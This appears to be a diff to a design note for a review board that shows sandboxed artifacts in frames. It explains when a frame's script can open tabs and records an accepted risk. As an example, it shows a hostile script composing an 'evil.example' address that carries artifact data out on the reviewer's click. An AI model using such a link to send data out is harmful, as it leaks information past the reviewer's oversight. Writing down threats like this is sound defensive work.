@@ -657,16 +657,18 @@ The tab is opened by the board page rather than from inside the frame: the sandb
 frame gives the frame the focus and the ancestor document its user activation, so this is an open
 the popup blocker lets through.
 
-The blocker alone does not tell that click from a script's own `link`: a press anywhere on the board
-activates the page for a few seconds. The focus rule does, for a frame the reader is not in. It
-leaves the frame that has the focus, which a click in it gives it, and which full size and Show give
-the picture or the step on screen so that its keys work. While a frame has it, that stage's script
-can open a tab nobody clicked for, one for each press the reader makes.
+The blocker alone does not tell that click from a script's own `link`: a press anywhere activates the
+page for up to five seconds. The focus rule refuses a frame that does not have the focus. Two ways
+stay open, one tab for each press. A frame that takes the focus by its own script, within the seconds a
+press on the board lends, can open one. So can the script of the frame that has the focus, on a press
+that was on no link; full size and Show give the picture or the step on screen the focus, so that its
+keys work. Refusing every link for those seconds would close the first, and was turned down: a link
+clicked soon after a press on the board would do nothing, and say nothing of why.
 
 **The risk this accepts**: an address is a channel. A hostile stage script can read nothing
 outside its own document, but it can compose `https://evil.example/?d=<whatever the artifact
 itself carries>`, dress it as an ordinary link, and have that address open on the reviewer's
-click, or on another press while its frame has the focus, before they read where it went. The address is not shown or confirmed first, by decision:
+click, or on another press as above, before they read where it went. The address is not shown or confirmed first, by decision:
 Chrome's own hover bubble already names a link's target, and the artifacts this board shows are
 the ones its own agent authored. A strip showing the full address with Open and Dismiss was
 built and reverted for that reason; what it cost was one extra click per link. `PROTOCOL.md`,
